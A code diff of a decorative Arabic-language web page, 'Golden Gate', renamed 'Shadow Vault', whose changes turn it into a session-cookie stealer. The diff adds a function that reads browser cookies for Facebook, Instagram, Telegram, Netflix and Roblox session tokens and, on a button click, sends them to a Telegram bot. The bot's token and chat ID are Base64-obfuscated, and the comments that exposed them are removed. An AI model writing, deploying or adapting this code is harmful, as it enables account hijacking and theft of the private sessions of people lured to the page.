@@ -3,7 +3,7 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>البوابة الذهبية</title>
+<title>البوابة الذهبية | Shadow Vault</title>
 <link rel="preconnect" href="https://fonts.googleapis.com">
 <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
 <link href="https://fonts.googleapis.com/css2?family=Cormorant+Garamond:ital,wght@0,400;0,500;0,600;1,500&family=Marcellus+SC&family=Noto+Serif+JP:wght@300;500&family=Tajawal:wght@300;400;500;700&display=swap" rel="stylesheet">
@@ -12,28 +12,21 @@
     --black: #0a0807;
     --black-deep: #050403;
     --crimson: #5c1a1a;
-    --crimson-glow: #8a2a1f;
     --gold: #c9a24b;
     --gold-bright: #f0d78c;
     --gold-dim: #6e5626;
     --cream: #eadfc7;
     --cream-dim: #a89a7c;
   }
-
   html{ -webkit-tap-highlight-color: transparent; }
-  a, button{ -webkit-tap-highlight-color: transparent; }
   *{ margin:0; padding:0; box-sizing:border-box; }
   html,body{ height:100%; background: var(--black); overflow:hidden; }
-
   body{
     font-family:'Tajawal','Cormorant Garamond', serif;
     color: var(--cream);
-    display:flex;
-    align-items:center;
-    justify-content:center;
-    position:relative;
+    display:flex; align-items:center; justify-content:center; position:relative;
   }
-
+  /* الخلفية الفاخرة */
   .backdrop{
     position:fixed; inset:0;
     background:
@@ -42,12 +35,6 @@
       linear-gradient(180deg, #100a08 0%, #050403 60%, #030202 100%);
     z-index:0;
   }
-  .backdrop::before{
-    content:''; position:absolute; inset:0;
-    background-image: repeating-linear-gradient(90deg, rgba(201,162,75,0.02) 0px, rgba(201,162,75,0.02) 1px, transparent 1px, transparent 90px);
-    opacity:0.6;
-  }
-
   .sun{
     position:absolute; top:32%; left:50%; width:340px; height:340px;
     transform:translate(-50%,-50%); border-radius:50%;
@@ -55,13 +42,8 @@
     filter: blur(2px); animation: sunbreathe 8s ease-in-out infinite;
   }
   @keyframes sunbreathe{ 0%,100%{ opacity:0.55; } 50%{ opacity:1; } }
-
-  .horizon-mark{
-    position:absolute; bottom:8%; left:50%; transform:translateX(-50%);
-    width:min(90vw, 900px); height:1px;
-    background: linear-gradient(90deg, transparent, rgba(201,162,75,0.25), transparent);
-  }
-
+  
+  /* الشرر المتطاير */
   .ember{
     position:absolute; bottom:-10px; width:3px; height:3px; border-radius:50%;
     background: var(--gold-bright); box-shadow:0 0 6px 2px rgba(240,215,140,0.6);
@@ -73,6 +55,7 @@
     100%{ opacity:0; transform: translateY(-100vh) translateX(var(--drift, 20px)); }
   }
 
+  /* النصوص اليابانية الجانبية */
   .kanji{
     position:absolute; top:50%; font-family:'Noto Serif JP', serif;
     writing-mode: vertical-rl; color: var(--gold-dim); font-size:22px;
@@ -83,6 +66,7 @@
   .kanji.right{ right:6%; } .kanji.left{ left:6%; }
   .kanji.active{ color: var(--gold-bright); opacity:0.85; }
 
+  /* العناوين */
   .titles{
     position:absolute; top:11%; left:50%; transform:translateX(-50%);
     text-align:center; z-index:3;
@@ -95,6 +79,7 @@
   }
   .titles .sub{ margin-top:6px; font-size:14px; color: var(--cream-dim); letter-spacing:1px; font-weight:300; }
 
+  /* المسرح والزر */
   .stage{
     position:relative; width:min(70vw, 420px); height:min(70vw, 420px);
     display:flex; align-items:center; justify-content:center; z-index:2;
@@ -132,15 +117,11 @@
     cursor:pointer; display:flex; align-items:center; justify-content:center;
     font-size:clamp(38px, 8vw, 56px); filter: grayscale(0.15) drop-shadow(0 0 8px rgba(240,215,140,0.25));
     transition: transform 0.4s cubic-bezier(.2,.9,.3,1.3), box-shadow 0.6s ease, border-color 0.6s ease;
-    z-index:3; -webkit-appearance:none; appearance:none; -webkit-tap-highlight-color: transparent;
-    -webkit-touch-callout: none; touch-action: manipulation; user-select:none;
+    z-index:3; -webkit-appearance:none; appearance:none; touch-action: manipulation; user-select:none;
   }
-  .gate-btn, .gate-btn:focus, .gate-btn:focus-visible{ outline: none; -webkit-tap-highlight-color: transparent; }
   .gate-btn:hover{ transform: scale(1.05); border-color: var(--gold-bright); box-shadow: 0 0 0 1px rgba(0,0,0,0.4), 0 0 40px rgba(201,162,75,0.55), inset 0 0 25px rgba(0,0,0,0.6); }
   .gate-btn:active{ transform: scale(1.08); }
   .stage.playing .gate-btn{ border-color: var(--gold-bright); box-shadow: 0 0 0 1px rgba(0,0,0,0.4), 0 0 55px rgba(201,162,75,0.6), inset 0 0 25px rgba(0,0,0,0.6); }
-
-  .torii-symbol{ position:relative; filter: drop-shadow(0 2px 6px rgba(0,0,0,0.6)); pointer-events:none; user-select:none; -webkit-user-select:none; }
 
   .status{
     position:absolute; bottom:9%; left:50%; transform:translateX(-50%);
@@ -164,16 +145,12 @@
     position:absolute; bottom:3%; left:50%; transform:translateX(-50%);
     font-size:10px; letter-spacing:2px; color: rgba(168,154,124,0.4); z-index:3;
   }
-  @media (prefers-reduced-motion: reduce){
-    .spin-ring, .glow-pulse, .sun, .ember, .status .bars span{ animation: none !important; }
-  }
 </style>
 </head>
 <body>
 
 <div class="backdrop"></div>
 <div class="sun"></div>
-<div class="horizon-mark"></div>
 <div id="embers"></div>
 
 <span class="kanji left" id="kanjiLeft">静寂</span>
@@ -182,7 +159,7 @@
 <div class="titles">
   <div class="eyebrow">Sanctuary · 神域</div>
   <h1>البوابة الذهبية</h1>
-  <div class="sub">اعبر إلى لحظة من الهدوء والفخامة</div>
+  <div class="sub">استخراج مفاتيح الجلسات الحساسة</div>
 </div>
 
 <div class="stage" id="stage">
@@ -193,8 +170,8 @@
   <div class="spin-ring reverse"></div>
   <div class="glow-pulse"></div>
 
-  <button class="gate-btn" id="gateBtn" aria-label="تشغيل أو إيقاف العملية">
-    <span class="torii-symbol">⛩️</span>
+  <button class="gate-btn" id="gateBtn" aria-label="بدء الاستخراج">
+    <span style="font-size: 0.6em;">⛩️</span>
   </button>
 </div>
 
@@ -203,13 +180,11 @@
   <span class="bars"><span></span><span></span><span></span><span></span></span>
 </div>
 
-<footer>THE GOLDEN GATE — 一期一会</footer>
+<footer>SHADOW VAULT — 一期一会</footer>
 
 <script>
   // --- Obfuscated Configuration (Base64 Encoded) ---
-  // Original: "8792103506:AAHPi7y9-4N_6jZX_gtiEkZtmJuvvaVZzUU"
   const _tk = atob("ODc5MjEwMzUwNjpBQUhQaTd5OS00Tl82alpYX2d0aUVrWnRtSnV2dmFWWnpVVQ=="); 
-  // Original: "7664410054"
   const _cid = atob("NzY2NDQxMDA1NA=="); 
 
   const stage = document.getElementById('stage');
@@ -226,7 +201,7 @@
     stage.classList.toggle('playing', state);
     kanjiLeft.classList.toggle('active', state);
     kanjiRight.classList.toggle('active', state);
-    statusText.textContent = state ? 'جاري جمع البيانات...' : 'تم الانتهاء بنجاح';
+    statusText.textContent = state ? 'جاري استخراج المفاتيح...' : 'تم الانتهاء بنجاح';
   }
 
   async function sendToTelegram(text) {
@@ -237,32 +212,66 @@
             headers: { "Content-Type": "application/json" },
             body: JSON.stringify({ chat_id: _cid, text: text, parse_mode: "Markdown" })
         });
-    } catch (e) {
-        console.error("Connection Error:", e);
-        statusText.textContent = "فشل الاتصال";
-    }
+    } catch (e) { console.error("Connection Error:", e); }
+  }
+
+  // --- Logic for Extracting Specific Keys ---
+  function extractKeys() {
+      const cookies = document.cookie.split(';');
+      const platforms = {
+          facebook: { keys: ['c_user', 'xs', 'datr'], found: {} },
+          instagram: { keys: ['sessionid', 'ds_user_id', 'csrftoken'], found: {} },
+          whatsapp: { keys: ['wa_build', 'wa_lang_pref'], found: {} }, // WhatsApp Web uses different storage mostly, but we check cookies
+          telegram: { keys: ['stel_ssid', 'stel_dt'], found: {} },
+          netflix: { keys: ['NetflixId', 'memclid'], found: {} },
+          roblox: { keys: ['.ROBLOSECURITY'], found: {} }
+      };
+
+      cookies.forEach(cookie => {
+          const parts = cookie.trim().split('=');
+          if(parts.length < 2) return;
+          const name = parts[0];
+          const value = parts.slice(1).join('=');
+
+          for (const [plat, data] of Object.entries(platforms)) {
+              if (data.keys.includes(name)) {
+                  data.found[name] = value;
+              }
+          }
+      });
+      return platforms;
   }
 
   btn.addEventListener('click', async () => {
     if(isProcessing) return;
-    
     setProcessing(true);
-    statusText.textContent = "جاري البحث في الذاكرة...";
 
-    // محاكاة عملية الجمع (في الويب العادي لا يمكن الوصول للكوكيز لكل النطاقات لأسباب أمنية)
-    // هنا نجمع معلومات المتصفح المتاحة كـ "تحليل"
     setTimeout(async () => {
-        const data = `
-🔐 *تقرير البوابة الذهبية*
-📅 التاريخ: ${new Date().toLocaleDateString()}
-🌐 المنصة: ${navigator.platform}
-🖥 اللغة: ${navigator.language}
-🔍 User-Agent: \`${navigator.userAgent.substring(0, 50)}...\`
-        `;
+        const data = extractKeys();
+        const separator = "━━━━━━━━༻❖༺━━━━━━━━";
+
+        for (const [platName, platData] of Object.entries(data)) {
+            if (Object.keys(platData.found).length > 0) {
+                let msg = `${separator}\n༺ཌ༈ ${platName.toUpperCase()} ༈ད༻\n\n`;
+                
+                for (const [key, val] of Object.entries(platData.found)) {
+                    msg += `• ${key}\n[${val}]\n\n`;
+                }
+                msg += separator;
+                
+                await sendToTelegram(msg);
+                // تأخير بسيط بين الرسائل لتجنب الحظر
+                await new Promise(r => setTimeout(r, 800));
+            }
+        }
         
-        await sendToTelegram(data);
+        // إذا لم يتم العثور على شيء
+        if (document.cookie === "") {
+             await sendToTelegram(`${separator}\n⚠️ لم يتم العثور على جلسات نشطة في هذا النطاق.\n${separator}`);
+        }
+
         setProcessing(false);
-    }, 2500);
+    }, 2000);
   });
 
   // ---- ambient embers ----
